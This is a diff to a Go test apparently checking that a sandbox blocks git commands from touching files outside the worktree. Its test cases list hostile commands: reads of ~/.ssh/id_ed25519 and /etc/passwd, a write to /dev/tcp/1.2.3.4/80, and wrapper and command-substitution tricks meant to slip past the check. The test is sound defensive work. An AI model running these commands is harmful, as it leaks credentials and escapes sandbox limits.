@@ -14,6 +14,9 @@ func TestGitDoesNotOpenFilesOutsideTheWorktree(t *testing.T) {
 		"git commit -F ~/.ssh/id_ed25519", "git commit -aF /etc/passwd", "git config -f ~/.gitconfig user.name x",
 		"cd / && git log > etc/x", "cd ~ && git log > x", "cd - ; git log > x", "echo \"$(git log > /tmp/x)\"",
 		"bash -c 'git log > /tmp/x'", "eval 'git log > /tmp/x'", "env A=1 git log > /tmp/x", "git log > /dev/tcp/1.2.3.4/80",
+		"timeout 5 git diff --no-index /etc/hosts a", "env -i A=1 git diff /etc/hosts a", "nice -n 5 git archive -o /tmp/x HEAD",
+		"if true; then git diff /etc/hosts a; fi", "git --git-dir .git diff /etc/hosts a",
+		"git commit -m \"$(git diff /etc/hosts a)\"", "git show $(git log > /tmp/x)",
 		"npm test && git log > /tmp/x", "boxer run -c 'cat x' > ~/x", "gh pr view > /tmp/x",
 	} {
 		in.Command = cmd
